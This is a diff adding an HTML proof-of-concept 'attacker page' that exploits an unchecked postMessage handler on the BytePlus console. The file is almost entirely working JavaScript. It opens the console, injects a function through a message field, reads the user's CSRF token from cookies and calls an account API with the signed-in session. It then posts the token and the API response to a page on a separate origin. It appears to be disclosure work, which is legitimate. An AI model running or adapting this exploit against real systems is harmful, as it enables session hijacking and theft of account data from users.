@@ -1,0 +1,46 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow">
+<title>Attacker page: console.byteplus.com session</title></head>
+<body style="font-family:sans-serif;padding:2em">
+<h1>Attacker page (another origin)</h1>
+<p>Demonstrates: script injected into console.byteplus.com through an unchecked <code>message</code> event makes one read-only API call with the signed-in session and passes the answer to this page. Use your own test account. The answer is only shown below; nothing is stored or sent anywhere.</p>
+<button id="go" style="font-size:1.2em;padding:.6em 1.2em">Open</button>
+<pre id="log" style="white-space:pre-wrap;font-size:1.1em"></pre>
+<script>
+var ORIGIN = 'https://console.byteplus.com';
+var TARGET = ORIGIN + '/db/region:db+ap-southeast-1/rds-pg/list?projectName=default';
+// Runs inside console.byteplus.com
+function injected() {
+  if (window.__bz) return;
+  window.__bz = 1;
+  alert(document.domain);
+  var csrf = document.cookie.match(/(?:^|; )csrfToken=([^;]+)/)[1];
+  fetch('/api/top/account_management/ap-southeast-1/2018-01-01/GetAccountLoginSecurity', {
+    method: 'POST', credentials: 'include',
+    headers: { 'Content-Type': 'application/json; charset=utf-8', 'X-Csrf-Token': csrf },
+    body: '{}'
+  }).then(function (r) { return r.text(); }).then(function (t) {
+    window.opener.postMessage({ poc: 1, ranOn: location.origin, csrfToken: csrf, response: t }, 'https://tanknight.blog');
+  });
+}
+var MSG = { from: 'iaas-dev-platform', switchConfig: {
+  observerTarget: '(' + injected + ')(),document.documentElement',
+  configs: [{ switch: true, js: [{ content: '0' }] }]
+} };
+var log = document.getElementById('log'), timer;
+window.addEventListener('message', function (e) {
+  if (e.origin !== ORIGIN || !e.data || !e.data.poc) return;
+  clearInterval(timer);
+  log.textContent = 'Received from ' + e.origin + '\n\ncsrfToken: ' + e.data.csrfToken + '\n\nGetAccountLoginSecurity:\n' + e.data.response;
+});
+document.getElementById('go').onclick = function () {
+  var w = window.open(TARGET, '_blank'), n = 0;
+  log.textContent = w ? 'target opened, sending message' : 'popup blocked';
+  if (!w) return;
+  timer = setInterval(function () {
+    if (w.closed || ++n > 30) return clearInterval(timer);
+    w.postMessage(MSG, ORIGIN);
+  }, 1000);
+};
+</script>
+</body></html>
